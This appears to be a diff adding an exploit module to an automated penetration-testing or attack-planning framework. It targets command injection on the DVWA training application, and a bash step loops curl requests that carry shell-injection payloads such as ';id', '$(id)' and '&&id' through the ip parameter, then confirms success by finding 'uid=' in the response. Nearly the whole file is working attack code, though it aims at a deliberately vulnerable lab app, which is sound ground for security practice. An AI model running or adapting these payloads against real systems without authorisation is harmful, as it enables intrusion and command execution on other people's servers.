@@ -1,0 +1,50 @@
+id: dvwa-cmdi
+match:
+  goal_type: [exploit]
+  asset_type: [web, app, endpoint, service]
+  prior_state:
+    - dvwa-reachable
+notes: "Command injection via the ip parameter on the DVWA Command Injection page at {dvwa_base_url}/vulnerabilities/exec/. Probes with ;id, |id, and $(id) payloads. Reports successful injection on detecting uid= in output."
+vars:
+  - dvwa_base_url
+  - dvwa_session
+  - dvwa_security
+noise: 3
+entry: none
+reversible: true
+steps:
+  - tool: bash
+    params:
+      command: |
+        set +e
+        base_url="{dvwa_base_url}"
+        session="{dvwa_session}"
+        security="${DVWA_SECURITY:-{dvwa_security}}"
+        security="${security:-low}"
+        
+        # Try multiple injection payloads
+        payloads=(";id" "|id" '$(id)' "`id`" "&&id" "||id")
+        success=""
+        injection_type=""
+        
+        for payload in "${payloads[@]}"; do
+          encoded=$(printf '%s' "$payload" | jq -sRr @uri 2>/dev/null || printf '%s' "$payload" | sed 's/;/%3B/g; s/|/%7C/g; s/ /%20/g')
+          resp=$(curl -sS -m 10 -b "PHPSESSID=$session" \
+            "$base_url/vulnerabilities/exec/?ip=$encoded&Submit=Submit" 2>/dev/null)
+          
+          if echo "$resp" | grep -q "uid="; then
+            success="true"
+            injection_type="$payload"
+            uid=$(echo "$resp" | grep -oP 'uid=\d+' | head -1)
+            break
+          fi
+        done
+        
+        if [ -n "$success" ]; then
+          echo "dvwa_cmdi=success injection_type=$injection_type $uid"
+        else
+          echo "dvwa_cmdi=failed all_payloads_tested"
+        fi
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
